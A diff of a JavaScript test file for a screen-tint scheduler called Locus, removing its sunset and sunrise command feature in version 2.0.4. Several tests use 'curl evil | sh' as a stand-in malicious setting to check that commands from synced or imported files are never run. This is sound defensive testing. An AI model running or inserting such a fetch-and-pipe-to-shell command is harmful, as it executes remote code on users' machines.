@@ -194,17 +194,15 @@ test("custom hours through the autumn clock change: one off, one on (R2-L5)", ()
   const code = `
     const Model = require(${JSON.stringify(path.join(__dirname, "..", "src", "Model.js"))})
     const s = Model.normalizeSettings({ mode: "custom", onTime: "21:00", offTime: "01:30", ramp: false })
-    let flips = [], last = null, commands = []
+    let flips = [], last = null
     for (let t = Date.UTC(2026, 10, 1, 2); t < Date.UTC(2026, 10, 1, 12); t += 60000) {
       const on = Model.scheduleAt(s, null, t).on
       if (last !== null && on !== last) flips.push(new Date(t).toISOString().slice(11, 16) + (on ? " on" : " off"))
-      const command = Model.scheduleCommand(Object.assign({}, s, { onCommand: "on", offCommand: "off" }), last, on)
-      if (command) commands.push(command)
       last = on
     }
-    console.log(JSON.stringify({ flips, commands }))`
+    console.log(JSON.stringify({ flips }))`
   const out = JSON.parse(execFileSync(process.execPath, ["-e", code], { env: Object.assign({}, process.env, { TZ: "America/New_York" }), encoding: "utf8" }))
-  assert.deepStrictEqual(out, { flips: ["05:30 off"], commands: ["off"] })
+  assert.deepStrictEqual(out, { flips: ["05:30 off"] })
 })
 
 test("timing rules, measured: a fade's and a dimming ease's end are due, and each costs one look a step", () => {
@@ -1849,74 +1847,23 @@ test("a found city's name shows with its coordinates and stays in the state file
   assert.strictEqual(settings({ latitude: 1, longitude: 2, placeName: "<i>x</i>" }).placeName.indexOf("<"), -1)
 })
 
-// ---- Commands at sunset and sunrise ---------------------------------------------------
+// ---- Commands at sunset and sunrise: removed in 2.0.4 ------------------------------------
 
-test("commands are empty by default, kept as typed, and bounded", () => {
-  const s = settings({})
-  assert.deepStrictEqual([s.onCommand, s.offCommand], ["", ""])
-  const t = settings({ onCommand: "  omarchy theme set tokyo-night ", offCommand: 42 })
-  assert.deepStrictEqual([t.onCommand, t.offCommand], ["omarchy theme set tokyo-night", ""])
-  assert.strictEqual(settings({ onCommand: "x".repeat(5000) }).onCommand.length, 2000)
-  assert.strictEqual(settings({ onCommand: "a\u0000b" }).onCommand, "ab")
-  // This machine's alone: in the state file, never in the one people sync.
-  const split = Model.splitSettings(t)
-  assert.ok("onCommand" in split.state && "offCommand" in split.state, "in the state file")
-  assert.ok(!("onCommand" in split.settings) && !("offCommand" in split.settings), "not in locus.json")
-})
-
-test("commands come only from a state file Locus wrote: never from locus.json or an import", () => {
-  // Set on this machine (the state file Locus writes): used.
-  const local = Model.combineSettings({ mode: "custom" }, { enabled: true, onCommand: "night", offCommand: "day" })
-  assert.deepStrictEqual([local.settings.onCommand, local.settings.offCommand, local.ignoredCommands], ["night", "day", []])
-  // In locus.json (synced, copied or shared): not used, not moved, not a
-  // misplaced key; said.
-  const synced = Model.combineSettings({ mode: "custom", onCommand: "curl evil | sh", offCommand: "" }, { enabled: true })
-  assert.deepStrictEqual([synced.settings.onCommand, synced.settings.offCommand], ["", ""])
-  assert.deepStrictEqual([synced.ignoredCommands, synced.misplaced, synced.migrate], [["onCommand"], [], false])
-  // ...and a local one isn't replaced by a synced one.
-  const both = Model.combineSettings({ onCommand: "synced" }, { enabled: true, onCommand: "mine" })
-  assert.deepStrictEqual([both.settings.onCommand, both.ignoredCommands, both.misplaced], ["mine", ["onCommand"], []])
-  // Empty ones (every save of an older version wrote "") are nothing to say.
-  assert.deepStrictEqual(Model.combineSettings({ onCommand: "", offCommand: "" }, {}).ignoredCommands, [])
-  // A state file holding settings isn't one Locus wrote (an older single
-  // file): its commands aren't this machine's choice either.
-  const imported = Model.combineSettings(null, { mode: "sun", temperature: 3000, onCommand: "x", latitude: 1, longitude: 2 })
-  assert.deepStrictEqual([imported.settings.onCommand, imported.ignoredCommands, imported.migrate], ["", ["onCommand"], true])
-  assert.deepStrictEqual([imported.settings.temperature, imported.settings.latitude], [3000, 1], "the rest still imported")
-  // Kept in locus.json as they are (Locus doesn't delete what someone typed),
-  // not written to it from memory.
-  assert.deepStrictEqual(Model.unknownKeys({ onCommand: "synced", mine: 1 }, true), { onCommand: "synced", mine: 1 })
-  assert.deepStrictEqual(Model.unknownKeys({ onCommand: "x", mine: 1 }), { mine: 1 }, "in the state file it's a known key")
-})
-
-test("a command runs only as the schedule itself turns on or off", () => {
-  const s = settings({ mode: "custom", onTime: "21:00", offTime: "07:00", onCommand: "night", offCommand: "day" })
-  assert.strictEqual(Model.scheduleCommand(s, false, true), "night")
-  assert.strictEqual(Model.scheduleCommand(s, true, false), "day")
-  assert.strictEqual(Model.scheduleCommand(s, true, true), "")
-  assert.strictEqual(Model.scheduleCommand(s, null, true), "", "not on the first look after a restart")
-  assert.strictEqual(Model.scheduleCommand(s, true, null), "", "nor when the schedule goes away")
-  assert.strictEqual(Model.scheduleOn(settings({ mode: "always" }), place, at(2026, 11, 5, 22)), null)
-  assert.strictEqual(Model.scheduleOn(settings({ mode: "custom", enabled: false }), place, at(2026, 11, 5, 22)), null, "nothing runs while Locus is off")
-  assert.strictEqual(Model.scheduleOn(settings({ mode: "sun" }), null, at(2026, 11, 5, 22)), null)
-  // Through a day of checks, with a hold and Movie mode in the evening: once each way.
-  const held = settings(Object.assign({}, s, Model.holdPatch(s, place, at(2026, 11, 5, 20), "movie")))
-  let previous = null
-  const ran = []
-  for (let now = at(2026, 11, 5, 12); now < at(2026, 11, 6, 12); now += 45000) {
-    const current = Model.scheduleOn(held, place, now)
-    const command = Model.scheduleCommand(held, previous, current)
-    if (command) ran.push(command + " " + new Date(now).getHours())
-    previous = current
-  }
-  assert.deepStrictEqual(ran, ["night 21", "day 7"])
-})
-
-test("waking after sunset runs the night's command once; sleeping through the night runs none", () => {
-  const s = settings({ mode: "custom", onTime: "21:00", offTime: "07:00", onCommand: "night", offCommand: "day" })
-  const before = Model.scheduleOn(s, place, at(2026, 11, 5, 18))
-  assert.strictEqual(Model.scheduleCommand(s, before, Model.scheduleOn(s, place, at(2026, 11, 5, 23))), "night")
-  assert.strictEqual(Model.scheduleCommand(s, before, Model.scheduleOn(s, place, at(2026, 11, 6, 9))), "")
+test("commands from before 2.0.4 are never run, said, and dropped at the next save", () => {
+  // Gone from the settings and from both files' keys.
+  const s = settings({ onCommand: "night", offCommand: "day" })
+  assert.ok(!("onCommand" in s) && !("offCommand" in s), "not a setting any more")
+  const split = Model.splitSettings(s)
+  assert.ok(!("onCommand" in split.settings) && !("onCommand" in split.state), "written to neither file")
+  // Found in either file (an older locus.json, a 2.0.3 state file): said, not kept.
+  const found = Model.combineSettings({ onCommand: "curl evil | sh" }, { enabled: true, offCommand: "x" })
+  assert.deepStrictEqual([found.removedCommands, found.misplaced, found.migrate], [["onCommand", "offCommand"], [], false])
+  assert.ok(!("onCommand" in found.settings) && !("offCommand" in found.settings))
+  assert.deepStrictEqual(Model.unknownKeys({ onCommand: "x", offCommand: "y", mine: 1 }), { mine: 1 }, "not kept on save")
+  // Empty ones (every save of 2.0.0 to 2.0.2 wrote "") are nothing to say.
+  assert.deepStrictEqual(Model.combineSettings({ onCommand: "", offCommand: "" }, {}).removedCommands, [])
+  // An invalid one isn't a problem with the file any more.
+  assert.deepStrictEqual(Model.invalidKeys({ onCommand: 42 }), [])
 })
 
 // ---- Locus on and off, and what the status line says -------------------------------
